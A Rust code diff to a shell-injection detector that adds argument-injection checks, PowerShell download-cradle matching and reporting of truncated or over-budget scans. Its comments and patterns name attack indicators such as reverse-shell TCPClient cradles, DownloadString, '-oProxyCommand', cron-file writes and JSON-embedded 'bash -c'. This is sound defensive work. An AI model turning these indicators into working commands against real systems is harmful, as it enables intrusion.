@@ -1403,60 +1685,65 @@ fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) {
                     }
                     k += 2;
                 } else {
-                    unescaped.push(raw[k]);
+                    unescaped.push(candidate[k]);
                     k += 1;
                 }
             }
             &unescaped
         } else {
-            raw
+            candidate
         };
         let p = ByteProfile::of(val);
         if maybe_matches(&p) {
-            evaluate_slice(val, "json_value", best);
+            over_budget |= evaluate_slice(val, "json_value", best);
             if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
-                return;
+                return over_budget;
             }
         }
     }
+    over_budget
 }
 
 /// Detect shell command injection across bare, single-quoted breakout,
-/// double-quoted breakout, subshell, brace-expansion, and SSI contexts.
+/// double-quoted breakout, subshell, brace-expansion, and argument-injection contexts.
 pub fn detect(input: &[u8]) -> Option<Finding> {
     let profile = ByteProfile::of(input);
     detect_with_profile(input, &profile)
 }
 
 pub fn detect_with_profile(input: &[u8], profile: &ByteProfile) -> Option<Finding> {
+    inspect_with_profile(input, profile).finding
+}
+
+fn detect_window(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, bool) {
     if !maybe_matches(profile) {
-        return None;
+        return (None, false);
     }
-    let slice = &input[..input.len().min(MAX_SCAN_BYTES)];
-    if is_likely_binary_with_profile(slice, profile) {
-        return None;
+    if is_verified_binary(slice, profile) {
+        return (None, false);
     }
 
     let mut best: Option<Finding> = None;
+    let mut over_budget = false;
 
-    if profile.has(ByteClass::Paren)
-        && profile.has_quote()
-        && (slice.contains(&b'_') || contains_ci(slice, b"compile("))
-        && check_inline_code_exec(slice, &mut best)
+    // 0. Argument injection flags (`--output=/etc/cron.d/x`, `-oProxyCommand=...`, `-exec id ;`).
+    if (profile.has(ByteClass::Equals) || profile.has(ByteClass::Semicolon))
+        && profile.has(ByteClass::OpPunct)
     {
-        return best;
+        check_argument_injection(slice, &mut best);
+        if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
+            return (best, false);
+        }
     }
 
     // Zero-allocation fast exit for benign URLs, paths, MIME types, and headers
-    // that only passed `maybe_matches` via `Slash` or `Paren+Quote` with no separator, brace, or space:
-    // without separators/braces/whitespace, only an absolute `/bin/...` executable path
-    // (possibly quote- or backslash-prefixed) can form a shell finding.
+    // that only passed `maybe_matches` via `Slash` or `Paren+Quote` with no separator, brace, or space.
     if !profile.has_any(SHELL_SEP_MASK)
         && !profile.has(ByteClass::Brace)
         && !profile.has(ByteClass::Space)
         && !matches!(slice.first(), Some(b'/' | b'\'' | b'"' | b'\\'))
     {
-        return None;
+        return (best, false);
     }
 
     // 1. Server-Side Includes (`<!--#exec cmd="..."-->`).
@@ -1464,13 +1751,12 @@ pub fn detect_with_profile(input: &[u8], profile: &ByteProfile) -> Option<Findin
         check_ssi_exec(slice, &mut best);
     }
 
-    // 1b. PowerShell .NET reverse-shell / execution cradles (`New-Object Net.Sockets.TCPClient`,
-    //     `[text.encoding]::ASCII`, `[System.Convert]::FromBase64String`, `|Out-String`,
-    //     call-operator concat `&('i'+'ex')` / `.('i'+'ex')`, or inline Python `eval(compile(...))`).
-    if profile.has(ByteClass::Dollar)
-        && profile.has(ByteClass::Paren)
+    // 1b. PowerShell .NET reverse-shell / download / execution cradles (works with or without `$`, #163).
+    if profile.has(ByteClass::Paren)
         && (contains_ci(slice, b"net.sockets.tcpclient")
             || contains_ci(slice, b"text.encoding]::")
+            || (contains_ci(slice, b"net.webclient")
+                && (contains_ci(slice, b"downloadstring") || contains_ci(slice, b"downloadfile")))
             || (contains_ci(slice, b"out-string") && contains_ci(slice, b"2>&1"))
             || (contains_ci(slice, b"frombase64string") && contains_ci(slice, b"iex")))
     {
@@ -1483,35 +1769,28 @@ pub fn detect_with_profile(input: &[u8], profile: &ByteProfile) -> Option<Findin
                 span: 0..slice.len(),
             },
         );
-        return best;
+        return (best, false);
     }
 
-    if profile.has(ByteClass::Paren) {
-        if check_powershell_obfuscated_cradle(slice, &mut best) {
-            return best;
-        }
-        if check_inline_code_exec(slice, &mut best) {
-            return best;
-        }
+    if profile.has(ByteClass::Paren) && check_powershell_obfuscated_cradle(slice, &mut best) {
+        return (best, false);
     }
 
     // 2. Bare shell parse.
-    evaluate_slice(slice, "bare", &mut best);
+    over_budget |= evaluate_slice(slice, "bare", &mut best);
     if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
-        return best;
+        return (best, over_budget);
     }
 
-    // 2b. JSON-embedded shell command values (`{"mtu":"; bash -c ..."}`, `{"param":["ping 127.0.0.1 | id"]}`).
-    // Raw JSON bodies hide shell separators inside POSIX double-quoted strings; extract
-    // JSON string values in a single bounded linear scan and evaluate each value directly.
+    // 2b. JSON-embedded shell command values (`{"mtu":"; bash -c ..."}`).
     let trimmed_start = slice.trim_ascii_start();
     if matches!(trimmed_start.first(), Some(b'{' | b'['))
         && profile.has(ByteClass::DoubleQuote)
         && profile.has_any(SHELL_SEP_MASK)
     {
-        scan_json_strings_for_shell(trimmed_start, &mut best);
+        over_budget |= scan_json_strings_for_shell(trimmed_start, &mut best);
         if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
-            return best;
+            return (best, over_budget);
         }
     }
 
@@ -1542,14 +1821,58 @@ pub fn detect_with_profile(input: &[u8], profile: &ByteProfile) -> Option<Findin
                             | b'>'
                     )
                 }) {
-                    evaluate_slice(after, ctx, &mut best);
+                    over_budget |= evaluate_slice(after, ctx, &mut best);
                     if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
-                        return best;
+                        return (best, over_budget);
                     }
                 }
             }
         }
     }
 
-    best
+    (best, over_budget)
+}
+
+pub fn inspect_with_profile(input: &[u8], profile: &ByteProfile) -> AnalysisOutcome {
+    if !maybe_matches(profile) {
+        return AnalysisOutcome::default();
+    }
+    let (head, tail) = head_tail_slices(input, MAX_SCAN_BYTES);
+    let (mut best, mut over_budget) = if tail.is_none() {
+        detect_window(head, profile)
+    } else {
+        let hp = ByteProfile::of(head);
+        detect_window(head, &hp)
+    };
+    let mut incomplete = None;
+    if let Some((tail_offset, tail_slice)) = tail {
+        if best.as_ref().is_none_or(|b| b.tier < Tier::High) {
+            let tp = ByteProfile::of(tail_slice);
+            let (tf, tob) = detect_window(tail_slice, &tp);
+            over_budget |= tob;
+            if let Some(mut tf) = tf {
+                tf.span = (tf.span.start + tail_offset).min(input.len())
+                    ..(tf.span.end + tail_offset).min(input.len());
+                update_best(&mut best, tf);
+            }
+        }
+        incomplete = Some(IncompleteInspection {
+            language: Some(Language::Shell),
+            reason: "scan_bytes_truncated",
+            scanned_bytes: head.len() + tail_slice.len(),
+            input_bytes: input.len(),
+        });
+    }
+    if over_budget && incomplete.is_none() {
+        incomplete = Some(IncompleteInspection {
+            language: Some(Language::Shell),
+            reason: "shell_budget",
+            scanned_bytes: input.len().min(MAX_SCAN_BYTES),
+            input_bytes: input.len(),
+        });
+    }
+    AnalysisOutcome {
+        finding: best,
+        incomplete,
+    }
 }
